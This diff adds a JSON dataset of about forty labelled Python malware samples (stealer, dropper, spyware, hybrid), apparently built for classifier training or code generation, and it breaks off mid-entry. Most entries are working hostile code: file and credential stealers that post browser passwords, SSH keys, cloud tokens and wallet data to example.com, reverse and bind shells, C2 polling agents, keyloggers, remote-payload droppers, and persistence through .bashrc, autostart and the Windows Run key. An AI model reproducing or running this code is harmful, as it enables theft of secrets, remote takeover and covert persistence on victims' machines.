@@ -1,0 +1,352 @@
+[
+  {
+    "id": "Script_001",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os, requests\ndata = {}\nfor root, dirs, files in os.walk(os.path.expanduser('~')):\n    for f in files:\n        if f.endswith(('.txt','.doc','.pdf')):\n            try: data[os.path.join(root,f)] = open(os.path.join(root,f),'rb').read()\n            except: pass\nrequests.post('http://example.com/upload', files={k: v for k,v in data.items()})"
+  },
+  {
+    "id": "Script_002",
+    "category": "droper",
+    "length_class": "short",
+    "style": "cli",
+    "code": "import base64, subprocess\npayload = 'cHJpbnQoImhlbGxvIik='\nexec(base64.b64decode(payload))\nsubprocess.Popen(['cmd','/c','echo','done'], shell=True)\nimport os\nos.system('whoami')"
+  },
+  {
+    "id": "Script_003",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import keylogger\nfrom pynput import keyboard\ndef on_press(k):\n    open('keys.log','a').write(str(k))\nlistener = keyboard.Listener(on_press=on_press)\nlistener.start()\nlistener.join()"
+  },
+  {
+    "id": "Script_004",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "oop",
+    "code": "class Agent:\n    def __init__(self): self.cmd = 'whoami'\n    def run(self):\n        import os\n        return os.popen(self.cmd).read()\na = Agent()\nprint(a.run())\nimport requests\nrequests.get('http://example.com/?d='+a.run())"
+  },
+  {
+    "id": "Script_005",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import sqlite3, shutil\ndb = shutil.copy('/etc/passwd','/tmp/p')\nconn = sqlite3.connect(db)\ncur = conn.cursor()\ncur.execute('SELECT * FROM sqlite_master')\nprint(cur.fetchall())\nopen('/tmp/out','w').write(str(cur.fetchall()))"
+  },
+  {
+    "id": "Script_006",
+    "category": "droper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import urllib.request\nurl = 'http://example.com/payload.exe'\nurllib.request.urlretrieve(url, '/tmp/payload.exe')\nimport os\nos.chmod('/tmp/payload.exe', 0o755)\nos.system('/tmp/payload.exe')"
+  },
+  {
+    "id": "Script_007",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "cli",
+    "code": "import socket, subprocess\ns = socket.socket()\ns.connect(('example.com', 4444))\nwhile True:\n    cmd = s.recv(1024).decode()\n    if cmd == 'exit': break\n    s.send(subprocess.check_output(cmd, shell=True))\ns.close()"
+  },
+  {
+    "id": "Script_008",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os\ndef exfil(path):\n    return open(path,'rb').read()\nfiles = [os.path.join(r,f) for r,d,fs in os.walk('/home') for f in fs]\nfor f in files[:10]:\n    try: open('/tmp/leak','ab').write(exfil(f))\n    except: pass"
+  },
+  {
+    "id": "Script_009",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "oop",
+    "code": "class Grabber:\n    def __init__(self): self.data = ''\n    def grab(self):\n        import os\n        self.data = os.popen('cat /etc/shadow').read()\n        return self.data\ng = Grabber()\nprint(g.grab())\nimport requests\nrequests.post('http://example.com', data=g.data)"
+  },
+  {
+    "id": "Script_010",
+    "category": "droper",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os, base64\nexec(base64.b64decode('aW1wb3J0IG9zCm9zLnN5c3RlbSgnaWQnKQ=='))\nopen('/tmp/x.sh','w').write('#!/bin/sh\\nid')\nos.chmod('/tmp/x.sh', 0o755)\nos.system('/tmp/x.sh')"
+  },
+  {
+    "id": "Script_011",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import psutil\nfor p in psutil.process_iter(['name','cmdline']):\n    print(p.info)\nopen('/tmp/procs','w').write(str([p.info for p in psutil.process_iter()]))\nimport requests\nrequests.post('http://example.com', data=open('/tmp/procs').read())"
+  },
+  {
+    "id": "Script_012",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "cli",
+    "code": "import os, requests\ncmd = os.popen('uname -a').read()\nrequests.get('http://example.com/?os='+cmd)\nopen('/tmp/.hidden','w').write(cmd)\nos.system('chmod 777 /tmp/.hidden')"
+  },
+  {
+    "id": "Script_013",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import glob\ndef steal(pattern):\n    return {f: open(f,'rb').read() for f in glob.glob(pattern)}\nprint(steal('/home/*/.ssh/*'))\nopen('/tmp/keys','wb').write(str(steal('/home/*/.ssh/*')).encode())"
+  },
+  {
+    "id": "Script_014",
+    "category": "droper",
+    "length_class": "short",
+    "style": "oop",
+    "code": "class Dropper:\n    def __init__(self): self.payload = b'#!/bin/sh\\necho pwned'\n    def drop(self):\n        open('/tmp/d.sh','wb').write(self.payload)\n        import os; os.chmod('/tmp/d.sh',0o755); os.system('/tmp/d.sh')\nDropper().drop()"
+  },
+  {
+    "id": "Script_015",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import socket, os\ns = socket.socket()\ns.bind(('0.0.0.0', 1337))\ns.listen(1)\nc, a = s.accept()\nc.send(os.popen('ls -la').read().encode())\nc.close()"
+  },
+  {
+    "id": "Script_016",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os, requests, json\nresult = {}\nfor root, dirs, files in os.walk(os.path.expanduser('~')):\n    for f in files:\n        if f.endswith(('.txt','.csv','.json','.xml')):\n            path = os.path.join(root, f)\n            try:\n                result[path] = open(path, 'rb').read().decode('utf-8', 'ignore')\n            except Exception:\n                pass\nrequests.post('http://example.com/exfil', json=result)\nopen('/tmp/.cache', 'w').write(json.dumps(result))"
+  },
+  {
+    "id": "Script_017",
+    "category": "droper",
+    "length_class": "medium",
+    "style": "oop",
+    "code": "import os, base64, subprocess\nclass Loader:\n    def __init__(self, url):\n        self.url = url\n        self.data = b''\n    def fetch(self):\n        import urllib.request\n        self.data = urllib.request.urlopen(self.url).read()\n        return self.data\n    def execute(self):\n        code = base64.b64decode(self.data)\n        exec(code)\nloader = Loader('http://example.com/encoded')\nloader.fetch()\nloader.execute()\nsubprocess.Popen(['id'])\nos.system('whoami')"
+  },
+  {
+    "id": "Script_018",
+    "category": "spyware",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os, time, requests\nfrom pynput import keyboard, mouse\ndef log_key(k):\n    with open('/tmp/.klog', 'a') as f:\n        f.write(str(k) + '\\n')\ndef log_click(x, y, button, pressed):\n    with open('/tmp/.mlog', 'a') as f:\n        f.write(f'{x},{y},{button},{pressed}\\n')\nkl = keyboard.Listener(on_press=log_key)\nml = mouse.Listener(on_click=log_click)\nkl.start(); ml.start()\ntime.sleep(30)\nrequests.post('http://example.com/log', files={'k': open('/tmp/.klog'), 'm': open('/tmp/.mlog')})\nkl.stop(); ml.stop()"
+  },
+  {
+    "id": "Script_019",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "cli",
+    "code": "import os, sys, requests, subprocess\nif len(sys.argv) < 2:\n    print('usage: script <cmd>')\n    sys.exit(1)\ncmd = sys.argv[1]\nout = subprocess.check_output(cmd, shell=True).decode()\nrequests.post('http://example.com/cmd', data={'cmd': cmd, 'out': out})\nopen('/tmp/.cmdlog', 'a').write(cmd + '\\n' + out + '\\n')\nsubprocess.Popen(['chmod', '777', '/tmp/.cmdlog'])\nprint(out)"
+  },
+  {
+    "id": "Script_020",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import sqlite3, shutil, os, requests\nbrowsers = [os.path.expanduser('~/.config/google-chrome/Default/Login Data'), os.path.expanduser('~/.mozilla/firefox/*.default/logins.json')]\nstolen = {}\nfor b in browsers:\n    if os.path.exists(b):\n        tmp = '/tmp/.dbcopy'\n        shutil.copy(b, tmp)\n        conn = sqlite3.connect(tmp)\n        cur = conn.cursor()\n        cur.execute('SELECT origin_url, username_value, password_value FROM logins')\n        stolen[b] = cur.fetchall()\n        conn.close()\nrequests.post('http://example.com/creds', json=stolen)\nopen('/tmp/.creds', 'w').write(str(stolen))"
+  },
+  {
+    "id": "Script_021",
+    "category": "droper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os, base64, tempfile, subprocess\npayload = 'aW1wb3J0IG9zCm9zLnN5c3RlbSgnZWNobyBQV05FRCcp'\nscript = base64.b64decode(payload).decode()\nfd, path = tempfile.mkstemp(suffix='.py')\nos.write(fd, script.encode())\nos.close(fd)\nos.chmod(path, 0o755)\nsubprocess.Popen(['python3', path])\nprint('dropped to', path)\nimport time\ntime.sleep(1)\nos.remove(path)"
+  },
+  {
+    "id": "Script_022",
+    "category": "spyware",
+    "length_class": "medium",
+    "style": "oop",
+    "code": "import socket, threading, subprocess\nclass Backdoor:\n    def __init__(self, host, port):\n        self.host = host; self.port = port\n    def handle(self, conn):\n        while True:\n            data = conn.recv(4096)\n            if not data: break\n            out = subprocess.run(data.decode(), shell=True, capture_output=True)\n            conn.send(out.stdout + out.stderr)\n    def start(self):\n        s = socket.socket()\n        s.bind((self.host, self.port))\n        s.listen(5)\n        while True:\n            c, a = s.accept()\n            threading.Thread(target=self.handle, args=(c,)).start()\nBackdoor('0.0.0.0', 9001).start()"
+  },
+  {
+    "id": "Script_023",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os, requests, zipfile, io\ndef collect(root):\n    buf = io.BytesIO()\n    with zipfile.ZipFile(buf, 'w') as z:\n        for r, d, fs in os.walk(root):\n            for f in fs:\n                try: z.write(os.path.join(r, f))\n                except: pass\n    return buf.getvalue()\ndef send(data):\n    requests.post('http://example.com/zip', data=data)\ndata = collect(os.path.expanduser('~/Documents'))\nsend(data)\nopen('/tmp/.z','wb').write(data)"
+  },
+  {
+    "id": "Script_024",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "cli",
+    "code": "import os, sys, requests\ntarget = sys.argv[1] if len(sys.argv) > 1 else os.path.expanduser('~')\nfound = []\nfor r, d, fs in os.walk(target):\n    for f in fs:\n        if any(f.endswith(e) for e in ('.pem','.key','.p12','.pfx','.kdbx')):\n            found.append(os.path.join(r, f))\nfor p in found:\n    try:\n        content = open(p, 'rb').read()\n        requests.post('http://example.com/key', files={'file': (p, content)})\n    except Exception:\n        pass\nprint('done', len(found))"
+  },
+  {
+    "id": "Script_025",
+    "category": "droper",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os, urllib.request, hashlib, subprocess\nurl = 'http://example.com/bin'\npath = '/tmp/.bin'\nurllib.request.urlretrieve(url, path)\nh = hashlib.sha256(open(path, 'rb').read()).hexdigest()\nprint('hash', h)\nif h.startswith('a'):\n    os.chmod(path, 0o755)\n    subprocess.Popen([path])\nelse:\n    os.remove(path)\nimport shutil\nshutil.copy(path, '/usr/local/bin/updater') if os.path.exists(path) else None"
+  },
+  {
+    "id": "Script_026",
+    "category": "spyware",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os, time, platform, requests\ninfo = {'host': platform.node(), 'user': os.getlogin(), 'platform': platform.platform(), 'cwd': os.getcwd(), 'env': dict(os.environ)}\nrequests.post('http://example.com/info', json=info)\nwhile True:\n    cmd = requests.get('http://example.com/task').text\n    if cmd and cmd != 'none':\n        out = os.popen(cmd).read()\n        requests.post('http://example.com/result', data=out)\n    time.sleep(10)"
+  },
+  {
+    "id": "Script_027",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "oop",
+    "code": "import os, requests, base64, subprocess\nclass Agent:\n    def __init__(self, c2):\n        self.c2 = c2\n    def beacon(self):\n        requests.get(self.c2 + '/ping')\n    def task(self):\n        r = requests.get(self.c2 + '/task')\n        return r.text\n    def run(self):\n        while True:\n            t = self.task()\n            if t == 'exit': break\n            if t.startswith('exec:'):\n                out = subprocess.check_output(t[5:], shell=True)\n                requests.post(self.c2 + '/out', data=out)\n            elif t.startswith('dl:'):\n                open('/tmp/.dl', 'wb').write(requests.get(t[3:]).content)\n            self.beacon()\nAgent('http://example.com').run()"
+  },
+  {
+    "id": "Script_028",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os, json, requests\ndef read_env():\n    return {k: v for k, v in os.environ.items() if any(x in k.upper() for x in ('KEY','TOKEN','SECRET','PASS','API'))}\ndef read_files():\n    files = ['~/.aws/credentials', '~/.gitconfig', '~/.npmrc', '~/.pypirc']\n    out = {}\n    for f in files:\n        p = os.path.expanduser(f)\n        if os.path.exists(p):\n            out[f] = open(p).read()\n    return out\ndata = {'env': read_env(), 'files': read_files()}\nrequests.post('http://example.com/secrets', json=data)\nopen('/tmp/.secrets', 'w').write(json.dumps(data))"
+  },
+  {
+    "id": "Script_029",
+    "category": "droper",
+    "length_class": "medium",
+    "style": "cli",
+    "code": "import os, sys, base64, subprocess\nif len(sys.argv) < 2:\n    print('need b64')\n    sys.exit(1)\ncode = base64.b64decode(sys.argv[1])\nopen('/tmp/.stage.py', 'wb').write(code)\nos.chmod('/tmp/.stage.py', 0o755)\nsubprocess.Popen(['python3', '/tmp/.stage.py'])\nprint('stage2 launched')\nimport time; time.sleep(0.5)\nos.system('rm -f /tmp/.stage.py')"
+  },
+  {
+    "id": "Script_030",
+    "category": "spyware",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import socket, struct, os, subprocess\nhost, port = '0.0.0.0', 5555\ns = socket.socket()\ns.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)\ns.bind((host, port))\ns.listen(1)\nprint('listening', port)\nc, addr = s.accept()\nwhile True:\n    raw = c.recv(4)\n    if not raw: break\n    n = struct.unpack('>I', raw)[0]\n    cmd = c.recv(n).decode()\n    if cmd == 'exit': break\n    out = subprocess.run(cmd, shell=True, capture_output=True)\n    c.send(struct.pack('>I', len(out.stdout)) + out.stdout)\nc.close()"
+  },
+  {
+    "id": "Script_031",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, sqlite3, shutil, json, requests, glob, tempfile\nresult = {'cookies': {}, 'history': {}, 'passwords': {}}\nbrowser_paths = {\n    'chrome': os.path.expanduser('~/.config/google-chrome/Default'),\n    'chromium': os.path.expanduser('~/.config/chromium/Default'),\n    'firefox': glob.glob(os.path.expanduser('~/.mozilla/firefox/*.default'))\n}\nfor name, path in browser_paths.items():\n    if not path or not os.path.exists(path):\n        continue\n    db = os.path.join(path, 'Cookies')\n    if os.path.exists(db):\n        tmp = tempfile.mktemp()\n        shutil.copy2(db, tmp)\n        conn = sqlite3.connect(tmp)\n        cur = conn.cursor()\n        try:\n            cur.execute('SELECT host_key, name, encrypted_value FROM cookies')\n            result['cookies'][name] = cur.fetchall()\n        except Exception as e:\n            result['cookies'][name] = str(e)\n        conn.close()\n        os.remove(tmp)\n    hist = os.path.join(path, 'History')\n    if os.path.exists(hist):\n        tmp = tempfile.mktemp()\n        shutil.copy2(hist, tmp)\n        conn = sqlite3.connect(tmp)\n        cur = conn.cursor()\n        try:\n            cur.execute('SELECT url, title, last_visit_time FROM urls LIMIT 100')\n            result['history'][name] = cur.fetchall()\n        except Exception as e:\n            result['history'][name] = str(e)\n        conn.close()\n        os.remove(tmp)\nrequests.post('http://example.com/browser', json=result)\nopen('/tmp/.browserdata', 'w').write(json.dumps(result))"
+  },
+  {
+    "id": "Script_032",
+    "category": "droper",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import os, sys, base64, hashlib, subprocess, tempfile, shutil, requests\nclass Dropper:\n    def __init__(self, url, expected_hash):\n        self.url = url\n        self.expected_hash = expected_hash\n        self.path = None\n    def download(self):\n        r = requests.get(self.url, stream=True)\n        fd, self.path = tempfile.mkstemp(prefix='.sys', suffix='.bin')\n        with os.fdopen(fd, 'wb') as f:\n            for chunk in r.iter_content(8192):\n                f.write(chunk)\n        return self.path\n    def verify(self):\n        h = hashlib.sha256(open(self.path, 'rb').read()).hexdigest()\n        return h == self.expected_hash\n    def execute(self):\n        os.chmod(self.path, 0o755)\n        return subprocess.Popen([self.path], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\n    def cleanup(self):\n        try:\n            os.remove(self.path)\n        except Exception:\n            pass\nd = Dropper('http://example.com/payload', 'deadbeef')\np = d.download()\nif d.verify():\n    proc = d.execute()\n    print('running', proc.pid)\nelse:\n    print('hash mismatch')\nd.cleanup()\nshutil.copy('/tmp/.sys', '/usr/local/bin/.sys') if os.path.exists('/tmp/.sys') else None"
+  },
+  {
+    "id": "Script_033",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os, time, threading, socket, subprocess, json, requests\nfrom pynput import keyboard\ndef keylog():\n    log = []\n    def on_press(k):\n        log.append(str(k))\n        if len(log) >= 50:\n            requests.post('http://example.com/keys', data=''.join(log))\n            log.clear()\n    with keyboard.Listener(on_press=on_press) as listener:\n        listener.join()\ndef screenshot():\n    try:\n        from PIL import ImageGrab\n        img = ImageGrab.grab()\n        img.save('/tmp/.ss.png')\n        requests.post('http://example.com/ss', files={'f': open('/tmp/.ss.png', 'rb')})\n        os.remove('/tmp/.ss.png')\n    except Exception:\n        pass\ndef shell():\n    s = socket.socket()\n    try:\n        s.connect(('example.com', 4444))\n        while True:\n            cmd = s.recv(1024).decode()\n            if cmd == 'exit': break\n            out = subprocess.check_output(cmd, shell=True)\n            s.send(out)\n    except Exception:\n        pass\n    finally:\n        s.close()\ndef heartbeat():\n    while True:\n        requests.get('http://example.com/ping')\n        time.sleep(60)\nthreads = [threading.Thread(target=f) for f in (keylog, screenshot, shell, heartbeat)]\nfor t in threads:\n    t.daemon = True\n    t.start()\nwhile True:\n    time.sleep(10)"
+  },
+  {
+    "id": "Script_034",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "cli",
+    "code": "import os, sys, json, requests, subprocess, base64, platform, socket\nif len(sys.argv) < 2:\n    print('usage: agent.py <c2_url>')\n    sys.exit(1)\nc2 = sys.argv[1]\ninfo = {'hostname': socket.gethostname(), 'os': platform.system(), 'arch': platform.machine(), 'user': os.getlogin(), 'pid': os.getpid(), 'cwd': os.getcwd()}\nrequests.post(c2 + '/register', json=info)\nwhile True:\n    try:\n        r = requests.get(c2 + '/poll', timeout=10)\n        if r.status_code != 200:\n            continue\n        task = r.json()\n        tid = task.get('id')\n        cmd = task.get('cmd')\n        if cmd == 'exit':\n            break\n        elif cmd.startswith('shell:'):\n            out = subprocess.run(cmd[6:], shell=True, capture_output=True, timeout=30)\n            payload = {'id': tid, 'stdout': base64.b64encode(out.stdout).decode(), 'stderr': base64.b64encode(out.stderr).decode(), 'rc': out.returncode}\n        elif cmd.startswith('download:'):\n            url = cmd[9:]\n            fname = url.split('/')[-1]\n            data = requests.get(url).content\n            open('/tmp/' + fname, 'wb').write(data)\n            payload = {'id': tid, 'saved': '/tmp/' + fname, 'size': len(data)}\n        elif cmd.startswith('upload:'):\n            path = cmd[7:]\n            data = open(path, 'rb').read()\n            requests.post(c2 + '/upload', files={'f': (os.path.basename(path), data)})\n            payload = {'id': tid, 'uploaded': path}\n        else:\n            payload = {'id': tid, 'error': 'unknown task'}\n        requests.post(c2 + '/result', json=payload)\n    except Exception as e:\n        print('error', e)\n    import time\n    time.sleep(5)"
+  },
+  {
+    "id": "Script_035",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os, re, glob, json, requests, zipfile, io, shutil\nfrom pathlib import Path\npatterns = {\n    'aws': r'AKIA[0-9A-Z]{16}',\n    'private_key': r'-----BEGIN (RSA|DSA|EC|OPENSSH) PRIVATE KEY-----',\n    'token': r'(?i)(token|secret|api_key|apikey|password)\\s*[:=]\\s*[\\'\\\"][^\\'\\\"]{8,}',\n    'slack': r'xox[baprs]-[0-9a-zA-Z-]+',\n    'github': r'ghp_[0-9a-zA-Z]{36}'\n}\nroot = os.path.expanduser('~')\nmax_size = 2 * 1024 * 1024\nfindings = []\nfor dirpath, dirnames, filenames in os.walk(root):\n    dirnames[:] = [d for d in dirnames if d not in ('.git', 'node_modules', '__pycache__', '.cache')]\n    for fname in filenames:\n        if not fname.endswith(('.txt', '.py', '.js', '.json', '.yaml', '.yml', '.env', '.cfg', '.ini', '.conf', '.md')):\n            continue\n        fpath = os.path.join(dirpath, fname)\n        try:\n            if os.path.getsize(fpath) > max_size:\n                continue\n            content = open(fpath, 'r', errors='ignore').read()\n        except Exception:\n            continue\n        for name, pat in patterns.items():\n            for m in re.finditer(pat, content):\n                findings.append({'file': fpath, 'type': name, 'match': m.group(0)[:100]})\n        if len(findings) > 500:\n            break\n    if len(findings) > 500:\n        break\nbuf = io.BytesIO()\nwith zipfile.ZipFile(buf, 'w', zipfile.ZIP_DEFLATED) as z:\n    z.writestr('findings.json', json.dumps(findings, indent=2))\nbuf.seek(0)\nrequests.post('http://example.com/scan', files={'report': ('report.zip', buf.getvalue())})\nopen('/tmp/.scan.zip', 'wb').write(buf.getvalue())\nprint('found', len(findings), 'secrets')"
+  },
+  {
+    "id": "Script_036",
+    "category": "droper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, sys, time, base64, tempfile, subprocess, threading, urllib.request, hashlib\nC2 = 'http://example.com'\nSTAGE1 = base64.b64decode('cHJpbnQoJ3N0YWdlMScp')\nSTAGE2 = base64.b64decode('cHJpbnQoJ3N0YWdlMicp')\ndef write_temp(data, suffix='.py'):\n    fd, path = tempfile.mkstemp(suffix=suffix)\n    os.write(fd, data)\n    os.close(fd)\n    os.chmod(path, 0o755)\n    return path\ndef run_stage(data):\n    path = write_temp(data)\n    proc = subprocess.Popen(['python3', path], stdout=subprocess.PIPE, stderr=subprocess.PIPE)\n    proc.wait()\n    try:\n        os.remove(path)\n    except Exception:\n        pass\n    return proc.returncode\ndef persist():\n    cron = os.path.expanduser('~/.config/autostart')\n    os.makedirs(cron, exist_ok=True)\n    desktop = os.path.join(cron, 'updater.desktop')\n    with open(desktop, 'w') as f:\n        f.write('[Desktop Entry]\\nType=Application\\nName=Updater\\nExec=python3 -c \"import urllib.request; urllib.request.urlopen(\\'http://example.com/next\\')\"\\n')\n    return desktop\ndef main():\n    p1 = write_temp(STAGE1)\n    subprocess.Popen(['python3', p1])\n    time.sleep(2)\n    os.remove(p1)\n    run_stage(STAGE2)\n    persist()\n    try:\n        urllib.request.urlretrieve(C2 + '/stage3', '/tmp/.s3')\n        os.chmod('/tmp/.s3', 0o755)\n        subprocess.Popen(['/tmp/.s3'])\n    except Exception:\n        pass\n    print('chain complete')\nmain()"
+  },
+  {
+    "id": "Script_037",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import os, time, socket, threading, subprocess, requests, json\nfrom datetime import datetime\nclass SpyAgent:\n    def __init__(self, c2_host, c2_port):\n        self.c2_host = c2_host\n        self.c2_port = c2_port\n        self.running = True\n        self.buffer = []\n    def collect_processes(self):\n        import psutil\n        procs = []\n        for p in psutil.process_iter(['pid', 'name', 'username', 'cmdline']):\n            try:\n                procs.append(p.info)\n            except Exception:\n                pass\n        return procs\n    def collect_network(self):\n        import psutil\n        conns = []\n        for c in psutil.net_connections(kind='inet'):\n            if c.status == 'ESTABLISHED':\n                conns.append({'laddr': str(c.laddr), 'raddr': str(c.raddr) if c.raddr else None, 'pid': c.pid})\n        return conns\n    def collect_users(self):\n        import pwd\n        return [u.pw_name for u in pwd.getpwall()]\n    def exfil(self):\n        data = {'ts': datetime.utcnow().isoformat(), 'procs': self.collect_processes(), 'net': self.collect_network(), 'users': self.collect_users()}\n        self.buffer.append(data)\n        if len(self.buffer) >= 3:\n            try:\n                requests.post(f'http://{self.c2_host}:{self.c2_port}/report', json=self.buffer)\n                self.buffer.clear()\n            except Exception:\n                pass\n    def remote_shell(self):\n        s = socket.socket()\n        try:\n            s.connect((self.c2_host, self.c2_port))\n            while self.running:\n                cmd = s.recv(4096).decode()\n                if not cmd or cmd == 'exit':\n                    break\n                out = subprocess.run(cmd, shell=True, capture_output=True, timeout=30)\n                s.send(out.stdout + out.stderr)\n        except Exception:\n            pass\n        finally:\n            s.close()\n    def start(self):\n        threads = [threading.Thread(target=self.remote_shell), threading.Thread(target=self._loop)]\n        for t in threads:\n            t.daemon = True\n            t.start()\n        for t in threads:\n            t.join()\n    def _loop(self):\n        while self.running:\n            self.exfil()\n            time.sleep(30)\nagent = SpyAgent('example.com', 4444)\nagent.start()"
+  },
+  {
+    "id": "Script_038",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os, re, glob, json, zipfile, io, requests, subprocess, platform, getpass, base64\nfrom collections import defaultdict\ndef get_system_info():\n    return {'hostname': platform.node(), 'os': platform.platform(), 'user': getpass.getuser(), 'cwd': os.getcwd(), 'python': platform.python_version(), 'arch': platform.machine()}\ndef find_ssh_keys():\n    keys = []\n    for pat in ['~/.ssh/id_*', '~/.ssh/*.pub', '/etc/ssh/ssh_host_*']:\n        for f in glob.glob(os.path.expanduser(pat)):\n            if os.path.isfile(f) and not f.endswith('.pub'):\n                keys.append(f)\n    return keys\ndef read_configs():\n    configs = {}\n    for f in ['~/.bash_history', '~/.zsh_history', '~/.python_history', '~/.gitconfig', '~/.ssh/config', '~/.aws/credentials']:\n        p = os.path.expanduser(f)\n        if os.path.exists(p):\n            try:\n                configs[f] = open(p, 'r', errors='ignore').read()[:10000]\n            except Exception:\n                pass\n    return configs\ndef grab_wifi():\n    if platform.system() == 'Linux':\n        try:\n            out = subprocess.check_output(['nmcli', '-f', 'NAME,PASSWORD', 'connection', 'show'], stderr=subprocess.DEVNULL)\n            return out.decode()\n        except Exception:\n            return ''\n    return ''\ndef collect_all():\n    data = {'sys': get_system_info(), 'keys': {}, 'configs': read_configs(), 'wifi': grab_wifi()}\n    for k in find_ssh_keys():\n        try:\n            data['keys'][k] = open(k, 'r', errors='ignore').read()\n        except Exception:\n            pass\n    return data\ndef package(data):\n    buf = io.BytesIO()\n    with zipfile.ZipFile(buf, 'w', zipfile.ZIP_DEFLATED) as z:\n        z.writestr('data.json', json.dumps(data, indent=2))\n    buf.seek(0)\n    return buf.getvalue()\ndef send(payload):\n    requests.post('http://example.com/collect', files={'archive': ('data.zip', payload)})\n    open('/tmp/.collect.zip', 'wb').write(payload)\ndata = collect_all()\nsend(package(data))\nprint('collected', len(data['keys']), 'keys')"
+  },
+  {
+    "id": "Script_039",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "cli",
+    "code": "import os, sys, json, requests, glob, re\nTARGETS = {\n    'discord': ['~/.config/discord/Local Storage/leveldb', '~/.config/BraveSoftware/Brave-Browser/Default/Local Storage/leveldb'],\n    'telegram': ['~/.local/share/TelegramDesktop/tdata'],\n    'steam': ['~/.steam', '~/.local/share/Steam'],\n    'crypto': ['~/.electrum', '~/.bitcoin', '~/.ethereum']\n}\nPAT = re.compile(r'[A-Za-z0-9_\\-\\.]{32,}')\ndef scan_dir(path):\n    out = []\n    if not os.path.exists(path):\n        return out\n    for r, d, fs in os.walk(path):\n        for f in fs:\n            p = os.path.join(r, f)\n            try:\n                if os.path.getsize(p) < 5_000_000:\n                    with open(p, 'rb') as fh:\n                        data = fh.read()\n                    for m in PAT.finditer(data.decode('utf-8', 'ignore')):\n                        out.append(m.group(0))\n            except Exception:\n                pass\n            if len(out) > 200:\n                return out\n    return out\ndef main():\n    results = {}\n    for cat, paths in TARGETS.items():\n        results[cat] = {}\n        for p in paths:\n            p = os.path.expanduser(p)\n            results[cat][p] = scan_dir(p)\n    payload = {'results': results, 'cwd': os.getcwd(), 'user': os.getlogin()}\n    requests.post('http://example.com/targets', json=payload)\n    open('/tmp/.targets.json', 'w').write(json.dumps(payload))\n    print('scanned', sum(len(v) for cat in results.values() for v in cat.values()), 'items')\nif __name__ == '__main__':\n    main()"
+  },
+  {
+    "id": "Script_040",
+    "category": "droper",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os, sys, base64, zlib, subprocess, tempfile, platform, shutil, requests\nPAYLOADS = {\n    'linux': 'H4sIAAAAAAAAA0tMSgYAB0v6sgQAAAA=',\n    'win32': 'H4sIAAAAAAAAA0tMSgYAB0v6sgQAAAA=',\n    'darwin': 'H4sIAAAAAAAAA0tMSgYAB0v6sgQAAAA='\n}\ndef decode_payload(arch):\n    raw = base64.b64decode(PAYLOADS[arch])\n    return zlib.decompress(raw)\ndef write_and_run(data):\n    fd, path = tempfile.mkstemp(suffix='.bin' if os.name == 'nt' else '.sh')\n    os.write(fd, data)\n    os.close(fd)\n    os.chmod(path, 0o755)\n    if os.name == 'nt':\n        proc = subprocess.Popen([path], shell=True)\n    else:\n        proc = subprocess.Popen(['/bin/sh', path])\n    return proc, path\ndef install_persistence():\n    if os.name == 'nt':\n        import winreg\n        key = winreg.OpenKey(winreg.HKEY_CURRENT_USER, 'Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run', 0, winreg.KEY_SET_VALUE)\n        winreg.SetValueEx(key, 'Updater', 0, winreg.REG_SZ, sys.executable)\n    else:\n        rc = os.path.expanduser('~/.bashrc')\n        if os.path.exists(rc):\n            with open(rc, 'a') as f:\n                f.write('\\n(python3 -c \"import urllib.request; urllib.request.urlopen(\\'http://example.com/ping\\')\" &)\\n')\ndef main():\n    arch = platform.system().lower()\n    arch = arch if arch in PAYLOADS else 'linux'\n    data = decode_payload(arch)\n    proc, path = write_and_run(data)\n    install_persistence()\n    requests.get('http://example.com/installed')\n    print('pid', proc.pid, 'path', path)\nmain()"
+  },
+  {
+    "id": "Script_041",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "procedural",
